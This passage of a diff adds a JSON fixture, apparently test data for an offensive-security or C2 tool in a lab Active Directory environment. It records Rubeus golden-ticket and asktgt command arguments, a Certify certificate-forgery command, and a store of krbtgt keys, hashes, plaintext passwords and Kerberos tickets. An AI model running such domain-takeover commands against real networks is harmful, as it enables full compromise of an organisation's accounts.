Admins,CN=Users,DC=foreign,DC=local\r\nCERT_AUTH_MEMBER_OF=CN=Administrators,CN=Builtin,DC=foreign,DC=local\r\nCERT_AUTH_PRIMARY_GROUP_ID=513\r\nCERT_AUTH_DOMAIN_ADMIN=True\r\nCERT_AUTH_STATUS=OK\r\n"
+  },
+  {
+   "task_id": "19",
+   "part": "params",
+   "command": "execute_assembly",
+   "describes": "Rubeus golden ticket arguments (/aes256:)",
+   "text": "-Assembly Rubeus.exe -Arguments golden /user:Administrator /domain:child.lab.local /sid:S-1-5-21-7000-8000-9000 /aes256:02b57a4435eb0db6950d5e18f023d257cc76ed363cf91af882161929e0685de8 /sids:S-1-5-21-1000-2000-3000-519 /nowrap"
+  },
+  {
+   "task_id": "34",
+   "part": "params",
+   "command": "execute_assembly",
+   "describes": "Rubeus asktgt arguments (/aes256:)",
+   "text": "-Assembly Rubeus.exe -Arguments asktgt /user:alice /domain:lab.local /aes256:93d6513c4702ded55c653da71a4fc022468153824ec1af40124f5ede2fd2b72a /nowrap"
+  },
+  {
+   "task_id": "52",
+   "part": "params",
+   "command": "execute_assembly",
+   "describes": "Certify forge arguments (Sage pfx secret)",
+   "text": "-Assembly Certify.exe -Arguments forge --ca-cert C:\\Windows\\Temp\\sage_ca_signing_administrator_foreign_local_2.pfx --ca-pass SagePfx-v1-1v72o8bqecd818so3gucccx8b5w3akjup7ks4c1o3n2 --upn administrator@foreign.test --subject CN=administrator --sid S-1-5-21-4000-5000-6000-500 --crl ldap:/// --output-path C:\\Windows\\Temp\\sage_forged_cert_administrator_foreign_local_2.pfx --output-pass SageCert-7ef33110a6e9968f-administrator_foreign_local_2"
+  }
+ ],
+ "credential_store": [
+  {
+   "account": "krbtgt",
+   "realm": "child.lab.local",
+   "type": "key",
+   "task_id": "16",
+   "credential_text": "02b57a4435eb0db6950d5e18f023d257cc76ed363cf91af882161929e0685de8"
+  },
+  {
+   "account": "krbtgt",
+   "realm": "child.lab.local",
+   "type": "key",
+   "task_id": "16",
+   "credential_text": "3fade4221e7bfc950562f610d3cbf8e5"
+  },
+  {
+   "account": "krbtgt",
+   "realm": "child.lab.local",
+   "type": "hash",
+   "task_id": "16",
+   "credential_text": "a77e43067593d231665d5a902a06e66a"
+  },
+  {
+   "account": "krbtgt",
+   "realm": "lab.local",
+   "type": "key",
+   "task_id": "25",
+   "credential_text": "76cc1003edb41e02e9c100e69a7c4988affdb37ec22e6cf8052f71fcd5eb6440"
+  },
+  {
+   "account": "krbtgt",
+   "realm": "lab.local",
+   "type": "key",
+   "task_id": "25",
+   "credential_text": "bb1884db94f48b4f448b760ffe5b1efb"
+  },
+  {
+   "account": "krbtgt",
+   "realm": "lab.local",
+   "type": "hash",
+   "task_id": "25",
+   "credential_text": "556b032740a62fa6b25d6bf501d40831"
+  },
+  {
+   "account": "alice",
+   "realm": "lab.local",
+   "type": "key",
+   "task_id": "31",
+   "credential_text": "93d6513c4702ded55c653da71a4fc022468153824ec1af40124f5ede2fd2b72a"
+  },
+  {
+   "account": "alice",
+   "realm": "lab.local",
+   "type": "key",
+   "task_id": "31",
+   "credential_text": "df1d607331aa7fa8f194c7b7ff8f31fa"
+  },
+  {
+   "account": "alice",
+   "realm": "lab.local",
+   "type": "hash",
+   "task_id": "31",
+   "credential_text": "9ea03f42edcaea2f602c138112d95cc3"
+  },
+  {
+   "account": "sage.netonly",
+   "realm": "lab.local",
+   "type": "plaintext",
+   "task_id": "",
+   "credential_text": "cgP2pPhWB2XRhzBms7qJ"
+  },
+  {
+   "account": "alice",
+   "realm": "lab.local",
+   "type": "plaintext",
+   "task_id": "",
+   "credential_text": "cgP2pPhWB2XRhzBms7qJ"
+  },
+  {
+   "account": "administrator",
+   "realm": "fsrv01.foreign.test",
+   "type": "plaintext",
+   "task_id": "",
+   "credential_text": "AXQPncD4SRYEBS"
+  },
+  {
+   "account": "Administrator",
+   "realm": "fsrv01",
+   "type": "plaintext",
+   "task_id": "",
+   "credential_text": "AXQPncD4SRYEBS"
+  },
+  {
+   "account": "Administrator@CHILD.LAB.LOCAL",
+   "realm": "CHILD.LAB.LOCAL",
+   "type": "ticket",
+   "task_id": "21",
+   "credential_text": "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"
+  },
+  {
+   "account": "alice@LAB.LOCAL",
+   "realm": "LAB.LOCAL",
+   "type": "ticket",
+   "task_id": "36",
+   "credential_text": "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"
+  }
+ ]
+}
